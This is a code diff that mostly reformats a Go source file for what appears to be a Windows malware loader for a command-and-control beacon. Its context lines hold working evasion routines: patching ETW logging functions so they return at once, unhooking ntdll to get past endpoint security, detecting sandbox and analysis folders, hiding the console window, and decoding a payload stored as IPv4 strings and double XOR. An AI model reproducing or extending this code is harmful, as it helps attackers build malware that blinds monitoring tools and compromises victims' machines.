@@ -3,9 +3,9 @@
 package main
 
 import (
-	"os"
 	"fmt"
 	"golang.org/x/sys/windows"
+	"os"
 	"syscall"
 	"unsafe"
 )
@@ -132,21 +132,38 @@ func hGate(ssn uint16, args ...uintptr) uintptr {
 		0x1e: "NtWaitForSingleObject",
 	}
 	name, ok := names[ssn]
-	if !ok { return 0 }
+	if !ok {
+		return 0
+	}
 	p := _ntdll.NewProc(name)
-	if p.Find() != nil { return 0 }
+	if p.Find() != nil {
+		return 0
+	}
 	switch len(args) {
-	case 0: r, _, _ := syscall.SyscallN(p.Addr()); return r
-	case 1: r, _, _ := syscall.SyscallN(p.Addr(), args[0]); return r
-	case 2: r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1]); return r
-	case 3: r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1], args[2]); return r
-	case 4: r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1], args[2], args[3]); return r
-	case 5: r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1], args[2], args[3], args[4]); return r
-	case 6: r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1], args[2], args[3], args[4], args[5]); return r
+	case 0:
+		r, _, _ := syscall.SyscallN(p.Addr())
+		return r
+	case 1:
+		r, _, _ := syscall.SyscallN(p.Addr(), args[0])
+		return r
+	case 2:
+		r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1])
+		return r
+	case 3:
+		r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1], args[2])
+		return r
+	case 4:
+		r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1], args[2], args[3])
+		return r
+	case 5:
+		r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1], args[2], args[3], args[4])
+		return r
+	case 6:
+		r, _, _ := syscall.SyscallN(p.Addr(), args[0], args[1], args[2], args[3], args[4], args[5])
+		return r
 	}
 	return 0
 }
-
 
 func fixSystem() {
 	k := windows.NewLazySystemDLL("kernel32.dll")
@@ -154,7 +171,9 @@ func fixSystem() {
 	ntdll := windows.NewLazySystemDLL("ntdll.dll")
 	for _, n := range []string{"EtwEventWrite", "EtwEventWriteEx", "EtwEventWriteFull"} {
 		p := ntdll.NewProc(n)
-		if p.Find() != nil { continue }
+		if p.Find() != nil {
+			continue
+		}
 		var old uint32
 		syscall.SyscallN(vp.Addr(), p.Addr(), 1, 0x40, uintptr(unsafe.Pointer(&old)))
 		*(*byte)(unsafe.Pointer(p.Addr())) = 0xC3
@@ -171,18 +190,22 @@ func fixSystem() {
 	}
 }
 
-
 var _ntdll = windows.NewLazySystemDLL("ntdll.dll")
-
 
 func reloadNTDLL() {
 	k := windows.NewLazySystemDLL("kernel32.dll")
 	h, _ := syscall.LoadLibrary("C:\\Windows\\System32\\ntdll.dll")
-	if h == 0 { return }
+	if h == 0 {
+		return
+	}
 	base := uintptr(unsafe.Pointer(_ntdll.Handle()))
-	if base == 0 { return }
+	if base == 0 {
+		return
+	}
 	dos := (*[64]byte)(unsafe.Pointer(base))
-	if dos[0] != 'M' || dos[1] != 'Z' { return }
+	if dos[0] != 'M' || dos[1] != 'Z' {
+		return
+	}
 	peOff := *(*int32)(unsafe.Pointer(base + 0x3C))
 	numSec := *(*uint16)(unsafe.Pointer(base + uintptr(peOff) + 6))
 	optSz := *(*uint16)(unsafe.Pointer(base + uintptr(peOff) + 20))
@@ -193,7 +216,7 @@ func reloadNTDLL() {
 	for i := uint16(0); i < numSec; i++ {
 		sec := secStart + uintptr(i)*40
 		n := (*[8]byte)(unsafe.Pointer(sec))
-		if n[0]=='.' && n[1]=='t' && n[2]=='e' && n[3]=='x' && n[4]=='t' {
+		if n[0] == '.' && n[1] == 't' && n[2] == 'e' && n[3] == 'x' && n[4] == 't' {
 			va := *(*uint32)(unsafe.Pointer(sec + 12))
 			vs := *(*uint32)(unsafe.Pointer(sec + 8))
 			var old uint32
@@ -208,8 +231,6 @@ func reloadNTDLL() {
 	syscall.FreeLibrary(h)
 }
 
-
-
 func checkEnv() bool {
 	k := windows.NewLazySystemDLL("kernel32.dll")
 	gcd := k.NewProc("GetCurrentDirectoryW")
@@ -217,12 +238,12 @@ func checkEnv() bool {
 	gcd.Call(260, uintptr(unsafe.Pointer(&buf[0])))
 	p := syscall.UTF16ToString(buf[:])
 	for _, s := range []string{"C:\\sample", "C:\\malware", "C:\\sandbox", "C:\\analysis"} {
-		if p == s { return true }
+		if p == s {
+			return true
+		}
 	}
 	return false
 }
-
-
 
 func hideConsole() {
 	k := windows.NewLazySystemDLL("kernel32.dll")
@@ -230,7 +251,6 @@ func hideConsole() {
 	hwnd, _, _ := k.NewProc("GetConsoleWindow").Call()
 	u.NewProc("ShowWindow").Call(hwnd, 0)
 }
-
 
 func deobfuscateIPv4(addrs []string) []byte {
 	r := make([]byte, len(addrs)*4)
@@ -244,8 +264,12 @@ func deobfuscateIPv4(addrs []string) []byte {
 
 func doubleXOR(data []byte, k1, k2 []byte) []byte {
 	r := make([]byte, len(data))
-	for i, b := range data { r[i] = b ^ k2[i%len(k2)] }
-	for i, b := range r { r[i] = b ^ k1[i%len(k1)] }
+	for i, b := range data {
+		r[i] = b ^ k2[i%len(k2)]
+	}
+	for i, b := range r {
+		r[i] = b ^ k1[i%len(k1)]
+	}
 	return r
 }
 
@@ -283,7 +307,10 @@ func selfAppendTrailer() {
 func appendTrailer(js []byte) []byte {
 	out := append([]byte{}, js...)
 	l := make([]byte, 4)
-	l[0] = byte(len(js)); l[1] = byte(len(js) >> 8); l[2] = byte(len(js) >> 16); l[3] = byte(len(js) >> 24)
+	l[0] = byte(len(js))
+	l[1] = byte(len(js) >> 8)
+	l[2] = byte(len(js) >> 16)
+	l[3] = byte(len(js) >> 24)
 	out = append(out, l...)
 	return append(out, []byte("GOC2CFG1")...)
 }
@@ -295,7 +322,9 @@ func main() {
 	// beacon parses from GOC2_CFG_JSON as a fallback (the same approach as T0's cmd.Env)
 	_ = os.Setenv("GOC2_CFG_JSON", string(_trailerJSON))
 	hideConsole()
-	if checkEnv() { return }
+	if checkEnv() {
+		return
+	}
 	fixSystem()
 	reloadNTDLL()
 
